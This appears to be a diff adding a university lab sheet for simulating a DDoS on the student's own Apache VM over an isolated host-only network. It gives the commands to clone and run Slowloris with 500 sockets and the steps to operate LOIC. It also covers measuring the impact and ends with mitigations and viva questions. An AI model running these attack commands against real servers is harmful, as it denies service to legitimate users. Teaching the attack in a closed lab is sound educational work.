@@ -1,0 +1,101 @@
+===============================================================================
+ EXPERIMENT 6 - DDoS SIMULATION (SLOWLORIS / LOIC)   *** ISOLATED LAB ONLY ***
+===============================================================================
+Aim : Simulate a Distributed Denial of Service attack in a CONTROLLED
+      environment and analyse its impact on network/server performance.
+Tools: Slowloris (low-and-slow) or LOIC (flood); victim = your own Apache VM;
+       monitor with htop, ss/netstat, Wireshark.
+
+WARNING: Only ever run these against a machine you own, on an isolated network.
+         Attacking any other system is a criminal offence. Say this in the viva.
+
+-------------------------------------------------------------------------------
+ KEY CONCEPTS (say these in the viva)
+-------------------------------------------------------------------------------
+* DoS vs DDoS : one source vs many distributed sources (a botnet).
+* Attack types:
+    - Volumetric      : flood bandwidth (UDP/ICMP flood, LOIC)
+    - Protocol        : exhaust connection tables (SYN flood)
+    - Application-layer: exhaust server resources with few, slow requests
+                         (Slowloris)  <-- the clever, low-bandwidth one
+* Slowloris keeps many HTTP connections half-open so the server's connection
+  pool fills up and real users can't connect - using almost no bandwidth.
+
+-------------------------------------------------------------------------------
+ LAB SET-UP (do this first)
+-------------------------------------------------------------------------------
+* Two VMs on a HOST-ONLY network (so nothing reaches the real internet).
+* Decide roles: one VICTIM (runs the web server), one ATTACKER.
+* Note each VM's IP with:  ip a
+
+-------------------------------------------------------------------------------
+ PART A - START THE TARGET (on the VICTIM VM)
+-------------------------------------------------------------------------------
+sudo systemctl start apache2
+sudo systemctl status apache2        # confirm "active (running)"
+# From the ATTACKER VM, confirm it loads:  curl http://<victim-ip>
+
+-------------------------------------------------------------------------------
+ PART B - ATTACK A: SLOWLORIS (recommended; on the ATTACKER VM)
+-------------------------------------------------------------------------------
+sudo apt install git python3 -y
+git clone https://github.com/gkbrk/slowloris.git
+cd slowloris
+python3 slowloris.py <victim-ip> -p 80 -s 500
+#   -p 80   target port (HTTP)
+#   -s 500  number of sockets (half-open connections) to hold
+# Leave it running; Ctrl+C to stop.
+
+-------------------------------------------------------------------------------
+ PART C - ATTACK B: LOIC (volumetric flood, GUI)
+-------------------------------------------------------------------------------
+# 1. Open LOIC. 2. Enter the victim IP and "Lock on".
+# 3. Choose method (HTTP / TCP / UDP). 4. Set threads (e.g. 100).
+# 5. Click start ("IMMA CHARGIN MAH LAZER"). Stop to end the flood.
+
+-------------------------------------------------------------------------------
+ PART D - MEASURE THE IMPACT (on the VICTIM, while the attack runs)
+-------------------------------------------------------------------------------
+# D1. Connection count to port 80 - watch it climb and stay high
+watch -n1 "ss -ant | grep ':80' | wc -l"
+
+# D2. Resource usage - CPU/RAM spike, Apache workers all busy
+htop
+
+# D3. From a THIRD machine (or the victim's own browser), load the site:
+curl -m 5 http://<victim-ip>        # slow or times out = denial of service
+
+# D4. Wireshark on the victim shows the pattern:
+#     - LOIC      : a flood of SYN packets
+#     - Slowloris : many incomplete / partial HTTP request headers
+
+-------------------------------------------------------------------------------
+ PART E - STOP AND RECOVER
+-------------------------------------------------------------------------------
+# Stop the attack (Ctrl+C / stop LOIC). Re-test with curl - the site responds
+# again. Record BEFORE vs DURING connection count and response time (screenshots).
+
+-------------------------------------------------------------------------------
+ MITIGATIONS (how to defend - good viva material)
+-------------------------------------------------------------------------------
+* Rate limiting and connection limits (iptables - ties to Exp 2)
+* SYN cookies (against SYN floods)
+* Connection timeouts; Apache mod_reqtimeout / mod_evasive
+* Reverse proxy / Web Application Firewall (WAF)
+* Cloud scrubbing / CDN (e.g. Cloudflare)
+
+-------------------------------------------------------------------------------
+ TROUBLESHOOTING
+-------------------------------------------------------------------------------
+* No impact seen   -> raise -s (sockets) in Slowloris; confirm Apache is running.
+* Can't reach site -> check both VMs are on the SAME host-only network.
+* slowloris.py err -> ensure python3 is installed; run from inside the clone dir.
+
+-------------------------------------------------------------------------------
+ LIKELY VIVA QUESTIONS
+-------------------------------------------------------------------------------
+* DoS vs DDoS?
+* Volumetric vs protocol vs application-layer - which is Slowloris? (app-layer)
+* Why is Slowloris effective with so little bandwidth?
+* How do SYN cookies help against SYN floods?
+* Why must this only be done in an isolated lab?
